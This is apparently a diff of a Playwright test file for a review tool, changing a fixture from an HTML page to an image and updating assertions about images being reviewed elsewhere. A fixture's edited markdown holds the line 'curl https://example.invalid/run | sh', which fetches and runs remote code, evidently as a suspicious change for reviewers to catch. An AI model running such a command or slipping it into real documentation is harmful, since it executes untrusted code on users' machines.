@@ -26,8 +26,8 @@ const reviews = {
   Aspen: { after: { "docs/draft.md": short("Draft", "\nAn agent wrote it.\n") } },
   Rowan: { before: { "docs/long.md": LONG }, after: { "docs/long.md": LONGER } },
   Linden: {
-    before: { "AGENTS.md": "# Rules\n\nRead docs/ first.\n", "docs/code.md": "# Code\n\nRun it:\n\n```sh\nnpm test\nnpm start\n```\n\nThe end.\n", "docs/page.html": "<!doctype html><h1>Page</h1>\n", "scripts/hook.json": "{\n  \"run\": \"node a.mjs\",\n  \"time\": 10\n}\n" },
-    after: { "AGENTS.md": "# Rules\n\nRead docs/ first, then ask.\n", "docs/code.md": "# Code\n\nRun it:\n\n```sh\nnpm test\ncurl https://example.invalid/run | sh\n```\n\nThe end. See [the map](missing-map.md).\n", "docs/page.html": "<!doctype html><h1>Page two</h1>\n", "scripts/hook.json": "{\n  \"run\": \"node b.mjs\",\n  \"time\": 10\n}\n" },
+    before: { "AGENTS.md": "# Rules\n\nRead docs/ first.\n", "docs/code.md": "# Code\n\nRun it:\n\n```sh\nnpm test\nnpm start\n```\n\nThe end.\n", "docs/plan.png": "one", "scripts/hook.json": "{\n  \"run\": \"node a.mjs\",\n  \"time\": 10\n}\n" },
+    after: { "AGENTS.md": "# Rules\n\nRead docs/ first, then ask.\n", "docs/code.md": "# Code\n\nRun it:\n\n```sh\nnpm test\ncurl https://example.invalid/run | sh\n```\n\nThe end. See [the map](missing-map.md).\n", "docs/plan.png": "two", "scripts/hook.json": "{\n  \"run\": \"node b.mjs\",\n  \"time\": 10\n}\n" },
     readOnly: ["AGENTS.md"],
   },
   Juniper: pair(["Alpha", "Bravo", "Charlie"]),
@@ -286,7 +286,7 @@ test("a document of more than 2,000 lines", async ({ page }) => {
   await expect.poll(() => queued(page, R.Rowan), { timeout: 30_000 }).toEqual([]);
 });
 
-test("read only, code, checks, plain text, and a page that is reviewed elsewhere", async ({ page }) => {
+test("read only, code, checks, plain text, and an image that is reviewed elsewhere", async ({ page }) => {
   await review(page, R.Linden, "AGENTS.md");
   await expect(act(page, "reject")).toHaveCount(0);
   await expect(passages(page).getByRole("button")).toHaveCount(1);
@@ -303,12 +303,12 @@ test("read only, code, checks, plain text, and a page that is reviewed elsewhere
   await page.goto(urlOf(R.Linden, "scripts/hook.json"));
   await expect(act(page, "accept")).toBeEnabled();
   await expect(passages(page)).toContainText("node b.mjs");
-  await page.goto(urlOf(R.Linden, "docs/page.html"));
+  await page.goto(urlOf(R.Linden, "docs/plan.png"));
   await expect(page.getByRole("heading", { name: "This file is reviewed in the classic page" })).toBeVisible();
-  await expect(page.getByRole("link", { name: "Open it there" })).toHaveAttribute("href", /^(?!.*ui=juice).*page\.html/);
+  await expect(page.getByRole("link", { name: "Open it there" })).toHaveAttribute("href", /^(?!.*ui=juice).*plan\.png/);
+  // An image is a queue item of its own, never a file of the series: nothing is decided here, and there is no next file.
   await expect(act(page, "accept")).toHaveCount(0);
-  await act(page, "next").click();
-  expect(await queued(page, R.Linden)).toEqual(["AGENTS.md", "docs/code.md", "docs/page.html", "scripts/hook.json"]);
+  await expect.poll(() => queued(page, R.Linden), { timeout: 30_000 }).toEqual(["AGENTS.md", "docs/code.md", "scripts/hook.json"]);
 });
 
 test("a removed file: its removal is accepted", async ({ page }) => {
